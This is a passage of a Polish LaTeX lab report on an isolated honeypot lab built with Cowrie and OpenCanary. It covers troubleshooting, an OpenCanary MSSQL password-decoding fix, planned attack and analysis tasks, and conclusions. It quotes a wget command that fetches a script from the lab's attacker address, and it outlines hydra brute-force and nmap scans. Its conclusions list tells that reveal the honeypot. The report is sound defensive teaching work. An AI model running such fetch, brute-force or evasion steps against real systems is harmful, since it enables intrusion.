+\paragraph{4. \texttt{wget} w sesji Cowrie kończy się błędem rozwiązywania nazwy.}
+Komenda \texttt{wget http://10.66.0.100/x.sh} zwróciła \texttt{Resolving 10.66.0.100 \ldots{}
+failed: Temporary failure in name resolution}. To nie jest błąd konfiguracji, tylko celowe
+zachowanie Cowrie: przed pobraniem sprawdzana jest funkcja \texttt{communication\_allowed()},
+która blokuje adresy z sieci prywatnych, a atakującemu pokazywany jest symulowany błąd DNS
+(kod \texttt{cowrie/commands/wget.py} w użytym obrazie). Komenda i tak trafia do logu
+(\texttt{cowrie.command.input}). W odizolowanej sieci zdalny serwer i tak nie byłby
+osiągalny. Przechwytywanie plików pokazano więc przez przesłanie pliku \texttt{x.sh}
+(\texttt{echo pwned}, 11~B) przez \texttt{scp}. Cowrie zapisał zdarzenie
+\texttt{cowrie.session.file\_upload}, a plik trafił do \texttt{lib/downloads/} pod nazwą równą
+jego skrótowi SHA-256:\\
+\sha{33512980d598fb73560910c9cf955332050366f9c25619c47ab9d14f329c195c}.
+
+\paragraph{5. Hasło MSSQL nie trafia do logu.}
+W pierwszym przebiegu testów zdarzenie 9001 zawierało login (\texttt{sa}), ale nie zawierało hasła, choć
+\texttt{tsql} je wysłał. Przyczyną jest błąd w \texttt{modules/mssql.py} OpenCanary 0.9.10.
+Hasło w pakiecie TDS LOGIN7 jest zaciemnione (XOR z \texttt{0xA5} i zamiana półbajtów), a kod
+odwracający tę operację powstał dla Pythona~2:
+\begin{lstlisting}
+_fdata = data[findex : findex + flen]          # bytes
+if field == "Password":
+    _fdata = "".join(map(decodePassChar, _fdata))  # ord() na int -> TypeError
+loginData[field] = _fdata.decode("utf-16")      # .decode() na str -> AttributeError
+...
+except Exception:
+    pass                                          # pole Password po cichu pomijane
+\end{lstlisting}
+W Pythonie~3 iteracja po \texttt{bytes} daje liczby całkowite, więc \texttt{ord()} zgłasza
+wyjątek. Nawet bez tego wynik byłby napisem (\texttt{str}), który nie ma metody
+\texttt{.decode()}. Wyjątek jest wyciszany, więc błąd nie jest nigdzie widoczny.
+Rozwiązanie: w \texttt{Containerfile} linia jest podmieniana poleceniem \texttt{sed} na
+\texttt{bytes(ord(decodePassChar(chr(b))) for b in \_fdata)}. Daje to poprawne bajty
+UTF-16, a sama formuła dekodowania pozostaje bez zmian. Ostatni warunek
+(\texttt{! grep -q}) sprawdza, że w pliku nie została błędna linia; jeśli przyszła wersja
+OpenCanary poprawi ten błąd, \texttt{sed} nic nie zmieni i budowa nadal przejdzie.
+
+Po przebudowie obrazu testy powtórzono. Polecenie
+\texttt{tsql -H 10.66.0.20 -p 1433 -U sa -P sa} dało o 12:19:49 UTC zdarzenie 9001 z polami
+\texttt{"UserName": "sa"} i \texttt{"Password": "sa"}, więc hasło trafia już do logu.
+
+% ---------------------------------------------------------------------
+\subsection{Scenariusze ataków (zadanie A)}\label{sec:zadA}
+\noindent\textbf{Autor: OSOBA 2 / OSOBA 3 -- do uzupełnienia}
+
+\todobox{zadanie A, red team (kontrolowane źródło ruchu)}{%
+Przygotować powtarzalny skrypt \texttt{attack.sh} uruchamiany w kontenerze \texttt{attacker}
+(np. przez dodatkowy wolumen tylko do odczytu w serwisie \texttt{attacker}) i opisać tu każdy scenariusz według schematu:
+\textbf{cel $\rightarrow$ komenda $\rightarrow$ technika MITRE ATT\&CK $\rightarrow$ oczekiwane
+zdarzenie w logu}. Wymagane scenariusze:
+\begin{enumerate}
+  \item Rekonesans \texttt{nmap -sT} oraz \texttt{nmap -sS}; porównać, co każdy z nich
+        zostawia w logach Cowrie i OpenCanary (połączenie pełne vs półotwarte)
+        (T1046~\cite{mitre_t1046}).
+  \item Brute force SSH narzędziem \texttt{hydra} (T1110.001~\cite{mitre_t1110_001}).
+  \item Sesja po \enquote{włamaniu}: komendy rozpoznawcze, próba \texttt{wget},
+        upload pliku przez \texttt{scp} (T1059~\cite{mitre_t1059}, T1105~\cite{mitre_t1105},
+        T1021~\cite{mitre_t1021}).
+  \item Próby logowania do FTP, HTTP, MSSQL i RDP (T1110, T1021).
+  \item Rozpoznanie honeypota (fingerprinting): sygnatury nmapa, niespójności
+        systemu (zob. rozdz.~\ref{sec:ograniczenia}).
+\end{enumerate}
+Do wstawienia: listing \texttt{attack.sh}, tabela scenariuszy (cel, komenda, technika,
+oczekiwany \texttt{eventid}/\texttt{logtype}), zrzuty ekranu z wykonania, wnioski z porównania
+\texttt{-sT}/\texttt{-sS}.}
+
+% ---------------------------------------------------------------------
+\subsection{Analiza zdarzeń (zadanie B)}\label{sec:zadB}
+\noindent\textbf{Autor: OSOBA 2 / OSOBA 3 -- do uzupełnienia}
+
+\todobox{zadanie B, blue team (analiza zdarzeń)}{%
+Napisać skrypt w Pythonie (\texttt{pandas}, \texttt{matplotlib}) parsujący
+\texttt{logs/cowrie/log/cowrie.json} i \texttt{logs/opencanary/opencanary.log}
+(JSON lines) i opisać tu:
+\begin{enumerate}
+  \item liczbę zdarzeń wg usługi i typu (\texttt{eventid}, \texttt{logtype}),
+  \item użyte loginy i hasła (ranking), z odfiltrowaniem artefaktów skanu \texttt{-sV} na Telnecie,
+  \item wpisane komendy (\texttt{cowrie.command.input}),
+  \item oś czasu ataku (wykres zdarzeń w czasie, z podziałem na usługi),
+  \item przechwycone pliki z ich SHA-256 (\texttt{cowrie.session.file\_upload}),
+  \item mapowanie zdarzeń na techniki MITRE ATT\&CK,
+  \item tabelę \textbf{scenariusz $\rightarrow$ wykryty? $\rightarrow$ identyfikator zdarzenia}
+        dla wszystkich scenariuszy z zadania A,
+  \item wykresy do dokumentu (\texttt{\textbackslash includegraphics} z katalogu \texttt{media/}).
+\end{enumerate}
+Do wstawienia: listing (lub fragmenty) skryptu, opis uruchomienia, tabele i wykresy.}
+
+% =====================================================================
+\newpage
+\section{Podsumowanie i wnioski}
+
+\subsection{Podsumowanie}
+Zbudowano działające, odizolowane laboratorium honeypotów uruchamiane jednym
+poleceniem \texttt{docker compose up -d --build}. Środowisko emuluje dwa typy systemów:
+serwer Linux (Cowrie: SSH, Telnet) i stację Windows (OpenCanary: FTP, HTTP, MSSQL, RDP).
+Jedynym źródłem ruchu jest kontrolowany kontener atakującego. W teście funkcjonalnym
+zebrano 191~zdarzeń Cowrie i 17~zdarzeń OpenCanary (w tym 12~dotyczących ruchu
+atakującego, wszystkie z adresu 10.66.0.100). Zarejestrowano rekonesans, 48 z 48~prób
+ataku słownikowego, komendy wykonane po przejęciu konta, nagranie sesji TTY, przesłany
+plik z jego skrótem SHA-256, logowania do FTP, panelu HTTP i MSSQL (wraz z hasłami) oraz
+połączenia RDP. W trakcie prac
+rozwiązano cztery problemy: brak zapisu logów Cowrie i dostęp kontenerów do hosta
+w Dockerze oraz błąd HTTP 500 i utratę hasła MSSQL w OpenCanary 0.9.10. Wyjaśniono też, dlaczego \texttt{wget}
+w sesji Cowrie kończy się symulowanym błędem DNS.
+
+\subsection{Wnioski}
+\begin{itemize}
+  \item Sieć \texttt{internal} w trybie \texttt{isolated} razem z brakiem publikowanych portów
+        to prosty i skuteczny sposób spełnienia wymogu \enquote{kontrolowanych źródeł ruchu}.
+        Samo \texttt{internal} nie wystarcza, bo zostawia kontenerom dostęp do usług hosta.
+        Izolacja wymaga też instalowania narzędzi na etapie budowy obrazu.
+  \item Honeypot daje logi o wysokiej wartości diagnostycznej: z samych zdarzeń da się
+        odczytać narzędzie (\texttt{SSH-2.0-libssh\_0.10.6} dla hydry, \texttt{USERNAME: "nmap"}
+        w RDP, \texttt{AppName: TSQL} w MSSQL), użyte dane uwierzytelniające i kolejność działań.
+  \item Logi wymagają interpretacji: skan wersji generuje w Cowrie \enquote{fałszywe} próby
+        logowania przez Telnet (7 z 54), więc proste liczenie \texttt{cowrie.login.failed}
+        zawyża statystyki ataków na hasła.
+  \item \textbf{Honeypot jest wykrywalny.} Przy domyślnej konfiguracji zdradzają go:
+        \begin{itemize}
+          \item sygnatura nmapa \texttt{Cowrie Honeypot telnetd} dla Telnetu,
+          \item domyślny system plików Cowrie: w \texttt{/etc/passwd} jest użytkownik \texttt{phil},
+          \item niespójność: baner SSH Ubuntu, a \texttt{uname} pokazuje jądro Debiana
+                (\texttt{6.1.0-21-amd64}, \texttt{Debian 6.1.90-1}),
+          \item nietypowy identyfikator \texttt{uid=9673} dla pierwszego konta użytkownika
+                (w Debianie i Ubuntu zwykle 1000),
+          \item uproszczona emulacja w OpenCanary: RDP obsługuje tylko pierwszy pakiet,
+                bez NTLM ani CredSSP, a MSSQL zrywa połączenie po logowaniu (\enquote{Bad token}).
+        \end{itemize}
+        Doświadczony atakujący rozpozna więc honeypot po kilku poleceniach. Do wykrywania
+        zautomatyzowanych ataków (skanery, boty słownikowe) taka wierność jednak wystarcza.
+\end{itemize}
+
+\subsection{Ograniczenia}\label{sec:ograniczenia}
+\begin{itemize}
+  \item Ruch jest w pełni syntetyczny i pochodzi z jednego źródła. Laboratorium nie pokazuje
+        skali ani różnorodności prawdziwych ataków z internetu.
+  \item Brak SMB: moduł OpenCanary wymaga prawdziwej Samby, więc typowy dla Windows wektor
+        (port 445) nie jest emulowany.
+  \item Emulacja OpenCanary jest płytka (RDP tylko pierwszy pakiet, MSSQL bez dalszej sesji).
+        Wymaga też własnych poprawek (HTTP 500, hasło MSSQL), które trzeba sprawdzać
+        przy każdej aktualizacji pakietu.
+  \item Cowrie celowo nie pobiera plików z adresów prywatnych, więc \texttt{wget}/\texttt{curl}
+        w sesji nie demonstruje przechwytywania malware w sieci izolowanej.
+  \item Wykrywalność opisana w punkcie Wnioski.
+  \item Logi są przechowywane lokalnie w plikach. Nie ma centralnego zbierania, alertów
+        ani ochrony integralności logów.
+\end{itemize}
+
+\subsection{Możliwe usprawnienia}
+\begin{itemize}
+  \item Ujednolicenie profilu systemu w Cowrie: baner SSH zgodny z jądrem Debiana, np.\\
+        \texttt{SSH-2.0-OpenSSH\_9.2p1 Debian-2+deb12u3}, albo własny system plików (\texttt{fs.pickle}, \texttt{honeyfs}) z usuniętym użytkownikiem
+        \texttt{phil} i typowymi UID.
+  \item Wyłączenie Telnetu w Cowrie lub zmiana jego zachowania, aby nie pasował do sygnatury nmapa.
+  \item Dodanie SMB przez kontener z Sambą i modułem audytu albo osobny honeypot SMB.
+  \item Wysyłka logów do systemu SIEM (np. stos ELK) i alerty w czasie rzeczywistym.
+  \item Kontrolowany serwer HTTP w \texttt{labnet} i zmiana listy dozwolonych sieci w Cowrie,
+        aby zademonstrować pobieranie plików przez \texttt{wget}.
+\end{itemize}
+
+\todobox{OSOBA 2 / OSOBA 3: wnioski z zadań A i B}{%
+\begin{itemize}
+  \item Zadanie A: wnioski z porównania \texttt{nmap -sT} i \texttt{-sS} (co widzi honeypot),
+        skuteczność fingerprintingu, czy wszystkie scenariusze dały zdarzenia (K1).
+  \item Zadanie B: najważniejsze obserwacje z analizy (rozkład zdarzeń, ranking haseł, oś czasu),
+        ocena K4, ewentualne luki w wykrywaniu (scenariusz bez zdarzenia).
+\end{itemize}}
+
+\newpage
+\section{Spis literatury}
+
+\printbibliography[heading=none]
+
+\end{document}
